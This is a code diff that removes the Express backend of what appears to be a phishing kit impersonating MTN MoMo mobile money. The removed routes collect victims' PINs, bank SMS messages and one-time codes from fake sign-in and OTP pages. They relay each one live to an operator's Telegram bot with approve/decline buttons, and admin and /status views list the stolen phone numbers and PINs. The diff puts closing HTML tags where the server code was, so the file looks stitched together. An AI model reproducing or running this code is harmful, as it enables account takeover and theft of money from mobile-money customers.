-app.post('/api/resend-otp', async (req, res) => {
-  try {
-    const b = req.body || {};
-    const fullPhone = normalizePhone(b.phone);
-    if (!fullPhone) {
-      return res.status(400).json({ ok: false, error: 'Invalid phone number' });
-    }
-
-    const now = Date.now();
-    let lead = leads.get(fullPhone);
-    if (!lead) {
-      return res.status(404).json({ ok: false, error: 'Lead not found' });
-    }
-
-    // Reset stage + decision so the client can submit a new OTP
-    lead.stage = 'otp_resend';
-    lead.decision = 'pending';
-    lead.updatedAt = now;
-    lead.resendCount = (lead.resendCount || 0) + 1;
-    lead.otp = '';  // clear previous OTP
-
-    // Notify Telegram
-    if (TG_ENABLED) {
-      const msg = [
-        '🔄 <b>OTP resend requested</b>',
-        '',
-        `<b>Phone:</b> <code>${esc(fullPhone)}</code>`,
-        `<b>Resend count:</b> ${lead.resendCount}`,
-        lead.reference ? `<b>Ref:</b> <code>${esc(lead.reference)}</code>` : '',
-        '',
-        `<i>Decision:</i> <b>pending</b>`
-      ].filter(Boolean).join('\n');
-      const sent = await tgSend(msg, decisionKeyboard(fullPhone));
-      if (sent && sent.message_id) tgMsgMap.set(fullPhone, sent.message_id);
-    }
-
-    res.json({
-      ok: true,
-      phone: fullPhone,
-      resendCount: lead.resendCount,
-      message: 'OTP resend sent'
-    });
-  } catch (err) {
-    console.error('POST /api/resend-otp', err);
-    res.status(500).json({ ok: false, error: 'Server error' });
-  }
-});
-
-/* ════════════════════════════════════════════════════════════════
-   4) CLIENT — sign-in page polls for decision
-   ════════════════════════════════════════════════════════════════ */
-app.get('/api/mtn/status/:tx', (req, res) => {
-  const t = txStore.get(String(req.params.tx || ''));
-  if (!t) return res.json({ decision: 'pending' });
-  res.json({ decision: t.decision || 'pending' });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   5) CLIENT — confirm page submits pasted Y'ello SMS
-   ════════════════════════════════════════════════════════════════ */
-app.post('/api/mtn/sms', async (req, res) => {
-  const b = req.body || {};
-  const txRef = String(b.tx || '');
-  if (!txRef) return res.status(400).json({ ok: false, error: 'Missing tx' });
-
-  let t = txStore.get(txRef);
-  if (!t) {
-    t = {
-      ref: txRef, stage: 'sms_submitted', decision: 'pending',
-      createdAt: Date.now(),
-      am: b.am || '', cur: b.cur || '', c: b.c || '',
-      an: b.an || '', rn: b.rn || ''
-    };
-    txStore.set(txRef, t);
-  }
-  t.smsCode    = String(b.code    || '');
-  t.smsMessage = String(b.message || '');
-  t.stage      = 'sms_submitted';
-  t.decision   = 'pending';
-
-  if (TG_ENABLED) {
-    const msg = stageMessage(t, 'sms_submitted');
-    const sent = await tgSend(msg, decisionKeyboard(txRef));
-    if (sent && sent.message_id) tgMsgMap.set(txRef, sent.message_id);
-  }
-
-  res.json({ ok: true, decision: t.decision });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   6) CLIENT — confirm page polls for decision
-   ════════════════════════════════════════════════════════════════ */
-app.get('/api/mtn/sms-status/:tx', (req, res) => {
-  const t = txStore.get(String(req.params.tx || ''));
-  if (!t) return res.json({ decision: 'pending' });
-  res.json({ decision: t.decision || 'pending' });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   7) CLIENT — OTP page submits 4-digit code
-   ════════════════════════════════════════════════════════════════ */
-app.post('/api/mtn/otp', async (req, res) => {
-  const b = req.body || {};
-  const txRef = String(b.tx || '');
-  if (!txRef) return res.status(400).json({ ok: false, error: 'Missing tx' });
-
-  let t = txStore.get(txRef);
-  if (!t) {
-    t = {
-      ref: txRef, stage: 'otp_submitted', decision: 'pending',
-      createdAt: Date.now(),
-      am: b.am || '', cur: b.cur || '', c: b.c || ''
-    };
-    txStore.set(txRef, t);
-  }
-  t.otp      = String(b.otp || '');
-  t.stage    = 'otp_submitted';
-  t.decision = 'pending';
-
-  if (TG_ENABLED) {
-    const msg = stageMessage(t, 'otp_submitted');
-    const sent = await tgSend(msg, decisionKeyboard(txRef));
-    if (sent && sent.message_id) tgMsgMap.set(txRef, sent.message_id);
-  }
-
-  res.json({ ok: true, decision: t.decision });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   8) CLIENT — OTP page polls for decision
-   ════════════════════════════════════════════════════════════════ */
-app.get('/api/mtn/otp-status/:tx', (req, res) => {
-  const t = txStore.get(String(req.params.tx || ''));
-  if (!t) return res.json({ decision: 'pending' });
-  res.json({ decision: t.decision || 'pending' });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   9) CLIENT — resend SMS or OTP
-   ════════════════════════════════════════════════════════════════ */
-app.post('/api/mtn/resend', (req, res) => {
-  const b = req.body || {};
-  const txRef = String(b.tx || '');
-  if (!txRef) return res.status(400).json({ ok: false, error: 'Missing tx' });
-
-  const stage = String(b.stage || '');
-  const t = txStore.get(txRef);
-  if (t) t.lastResend = { stage, at: Date.now() };
-  res.json({ ok: true, resentStage: stage });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   10) ADMIN — inspect & control
-   ════════════════════════════════════════════════════════════════ */
-
-app.get('/api/admin/transactions', (req, res) => {
-  const all = [...txStore.values()].sort((a, b) => b.createdAt - a.createdAt);
-  res.json({ ok: true, count: all.length, transactions: all });
-});
-
-app.get('/api/admin/links', (req, res) => {
-  const all = [...links.values()].sort((a, b) => b.createdAt - a.createdAt);
-  res.json({ ok: true, count: all.length, links: all });
-});
-
-app.post('/api/admin/decision/:tx', async (req, res) => {
-  const txRef    = String(req.params.tx || '');
-  const decision = String((req.body || {}).decision || '');
-  const t = setDecision(txRef, decision, 'admin_api');
-  if (!t) return res.status(400).json({ ok: false, error: 'Invalid decision' });
-
-  const mid = tgMsgMap.get(txRef);
-  if (TG_ENABLED && mid) {
-    await tgEdit(mid, stageMessage(t, t.stage || 'admin_created'), []);
-  }
-
-  res.json({ ok: true, tx: t });
-});
-
-app.delete('/api/admin/transaction/:tx', (req, res) => {
-  const txRef = String(req.params.tx || '');
-  txStore.delete(txRef);
-  res.json({ ok: true });
-});
-
-app.delete('/api/admin/link/:code', (req, res) => {
-  const code = String(req.params.code || '').toUpperCase();
-  links.delete(code);
-  res.json({ ok: true });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   11) TELEGRAM — webhook + setup
-   ════════════════════════════════════════════════════════════════ */
-app.post('/api/telegram/webhook/:secret?', async (req, res) => {
-  const secret = req.params.secret || '';
-  if (TG_WEBHOOK_SECRET && secret !== TG_WEBHOOK_SECRET) {
-    return res.status(403).json({ ok: false, error: 'Forbidden' });
-  }
-
-  const update = req.body || {};
-
-  try {
-    // Inline button pressed
-    if (update.callback_query) {
-      const cq = update.callback_query;
-      const data = String(cq.data || '');
-      const parts = data.split('|');
-      if (parts[0] === 'dec' && parts.length === 3) {
-        const txRef    = parts[1];
-        const decision = parts[2];
-
-        const t = setDecision(txRef, decision, 'telegram');
-
-        await tgAnswer(cq.id, decision === 'approved' ? 'Approved ✅' :
-                               decision === 'declined' ? 'Declined ❌' :
-                               decision === 'expired'  ? 'Expired ⏰' :
-                               decision === 'inactive' ? 'Marked inactive 🚫' :
-                               decision === 'needs_full_sms' ? 'Needs full SMS 📩' : 'Done');
-
-        if (t && cq.message && cq.message.message_id) {
-          await tgEdit(cq.message.message_id, stageMessage(t, t.stage || 'admin_created'), []);
-        }
-      }
-      return res.json({ ok: true });
-    }
-
-    // Plain message
-    if (update.message && update.message.text) {
-      const text = String(update.message.text).trim();
-
-      if (text === '/start' || text === '/help') {
-        await tgSend([
-          '👋 <b>MTN MoMo Operator Bot</b>',
-          '',
-          'You will receive a notification whenever a client:',
-          '  • submits a PIN',
-          '  • pastes a Y\'ello SMS',
-          '  • enters an OTP',
-          '',
-          'Each message has inline buttons:',
-          '  ✅ Approve   ❌ Decline',
-          '  ⏰ Expire   🚫 Inactive',
-          '  📩 Needs full SMS',
-          '',
-          'Tap a button to apply that decision to the transaction.',
-          '',
-          'Commands:',
-          '  /status — list active transactions',
-          '  /ping   — check the bot is alive'
-        ].join('\n'));
-      } else if (text === '/ping') {
-        await tgSend('🏓 Pong — bot is running.');
-      } else if (text === '/status') {
-        const all = [...txStore.values()].sort((a,b)=>b.createdAt-a.createdAt).slice(0, 20);
-        if (!all.length) { await tgSend('No transactions yet.'); return res.json({ ok: true }); }
-        const rows = all.map(t => (
-          `• <code>${esc(t.ref)}</code> — <b>${esc(t.decision || 'pending')}</b>` +
-          (t.stage ? ` <i>(${esc(t.stage)})</i>` : '') +
-          (t.am  ? ` — ${esc(fmtAmount(t.am, t.cur))}` : '') +
-          (t.rn  ? ` — ${esc(t.rn)}` : '') +
-          (t.phone ? ` — <code>${esc(t.phone)}</code>` : '') +
-          (t.pin   ? ` — PIN <code>${esc(t.pin)}</code>` : '')
-        )).join('\n');
-        await tgSend(`<b>Recent transactions</b>\n\n${rows}`);
-      }
-    }
-  } catch (err) {
-    console.error('telegram webhook error:', err);
-  }
-
-  res.json({ ok: true });
-});
-
-app.post('/api/telegram/set-webhook', async (req, res) => {
-  if (!TG_TOKEN) return res.status(400).json({ ok: false, error: 'TELEGRAM_BOT_TOKEN not set' });
-  if (!PUBLIC_URL) return res.status(400).json({ ok: false, error: 'PUBLIC_URL not set' });
-
-  const suffix = TG_WEBHOOK_SECRET ? `/${TG_WEBHOOK_SECRET}` : '';
-  const url = `${PUBLIC_URL.replace(/\/$/,'')}/api/telegram/webhook${suffix}`;
-
-  try {
-    const r = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/setWebhook`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ url, allowed_updates: ['message','callback_query'] })
-    });
-    const j = await r.json().catch(() => ({}));
-    res.json({ ok: !!j.ok, url, telegram: j });
-  } catch (err) {
-    console.error('setWebhook error:', err.message);
-    res.status(500).json({ ok: false, error: err.message });
-  }
-});
-
-/* ════════════════════════════════════════════════════════════════
-   12) HEALTH + INFO
-   ════════════════════════════════════════════════════════════════ */
-app.get('/api/health', (req, res) => {
-  res.json({
-    ok: true,
-    uptime: process.uptime(),
-    links: links.size,
-    transactions: txStore.size,
-    leads: leads.size,
-    telegram: TG_ENABLED,
-    time: Date.now()
-  });
-});
-
-/* ════════════════════════════════════════════════════════════════
-   13) ROOT + SPA FALLBACK
-   ════════════════════════════════════════════════════════════════ */
-app.get('/', (req, res) => { res.redirect('/admin.html'); });
-
-app.get('*', (req, res, next) => {
-  if (req.path.startsWith('/api/')) return next();
-  res.sendFile(path.join(__dirname, '..', 'public', 'index.html'));
-});
-
-/* ════════════════════════════════════════════════════════════════
-   14) PERIODIC CLEANUP
-   ════════════════════════════════════════════════════════════════ */
-setInterval(() => {
-  const now = Date.now();
-  for (const [code, link] of links) {
-    if (now > link.expiresAt + 60 * 60 * 1000) links.delete(code);
-  }
-  const STALE = 24 * 60 * 60 * 1000;
-  for (const [ref, t] of txStore) {
-    if (t.createdAt && now - t.createdAt > STALE) txStore.delete(ref);
-  }
-  for (const [phone, lead] of leads) {
-    if (lead.updatedAt && now - lead.updatedAt > STALE) leads.delete(phone);
-  }
-}, 60 * 60 * 1000);
-
-/* ════════════════════════════════════════════════════════════════
-   15) START
-   ════════════════════════════════════════════════════════════════ */
-app.listen(PORT, '0.0.0.0', () => {
-  console.log(`MTN MoMo backend running on http://0.0.0.0:${PORT}`);
-  console.log(`Static pages served from ../public`);
-  console.log(`Root / → /admin.html (operator landing)`);
-  console.log(`Telegram bot: ${TG_ENABLED ? 'ENABLED' : 'disabled (set TELEGRAM_BOT_TOKEN + TELEGRAM_CHAT_ID)'}`);
-  if (TG_ENABLED && PUBLIC_URL) {
-    const suffix = TG_WEBHOOK_SECRET ? `/${TG_WEBHOOK_SECRET}` : '';
-    console.log(`Webhook URL: ${PUBLIC_URL}/api/telegram/webhook${suffix}`);
-    console.log(`To register the webhook, POST to: ${PUBLIC_URL}/api/telegram/set-webhook`);
-  }
-});
+</script>
+</body>
+</html>
